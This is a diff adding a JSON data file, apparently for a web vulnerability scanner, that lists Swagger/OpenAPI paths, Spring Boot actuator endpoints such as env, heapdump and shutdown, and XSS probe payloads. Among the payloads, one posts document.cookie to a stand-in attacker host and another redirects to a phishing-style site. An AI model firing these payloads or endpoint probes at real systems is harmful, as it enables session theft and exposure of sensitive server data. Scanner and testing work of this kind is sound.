@@ -1,0 +1,53 @@
+{
+  "swagger_paths": [
+    "/swagger-ui.html",
+    "/swagger-ui/index.html",
+    "/doc.html",
+    "/swagger.json",
+    "/api/docs/swagger.json",
+    "/swagger-ui/",
+    "/v2/api-docs",
+    "/v3/api-docs",
+    "/api-docs",
+    "/openapi.yaml",
+    "/openapi.json"
+  ],
+  "actuator_paths": [
+    "/actuator/auditevents",
+    "/actuator/beans",
+    "/actuator/caches",
+    "/actuator/conditions",
+    "/actuator/configprops",
+    "/actuator/env",
+    "/actuator/flyway",
+    "/actuator/health",
+    "/actuator/httpexchanges",
+    "/actuator/info",
+    "/actuator/integrationgraph",
+    "/actuator/loggers",
+    "/actuator/liquibase",
+    "/actuator/metrics",
+    "/actuator/mappings",
+    "/actuator/quartz",
+    "/actuator/scheduledtasks",
+    "/actuator/sessions",
+    "/actuator/shutdown",
+    "/actuator/startup",
+    "/actuator/threaddump",
+    "/actuator/heapdump",
+    "/actuator/logfile",
+    "/actuator/Prometheus"
+  ],
+  "xss_reference_payloads": [
+    "<script>1</script>",
+    "<img src=\"x\" onerror=\"alert('XSS!');\">",
+    "<a href=\"javascript:location.href='https://钓鱼网站.com';\">点击此处</a>",
+    "<script>fetch('https://evil.example.com/steal', { method: 'POST', body: document.cookie })</script>",
+    "<svg/onload=alert('XSS')>",
+    "<!--\"><img src=\"1\" onerror=\"alert('XSS')\" /> -->",
+    "<script>eval('alert(\"XSS\")');</script>",
+    "<details open onsummary=\"alert('XSS')\">",
+    "<img src=\"x\" onerror=\"this.src='data:image/gif;base64,R0lGODlhAQABAIABAP///wAAACH5BAAAAAAALAAAAAABAAEAAAICRAEAOw==' onerror='alert(\"XSS\")'\">",
+    "<style>.xss {background-image:expression(alert('XSS'))}</style>"
+  ]
+}
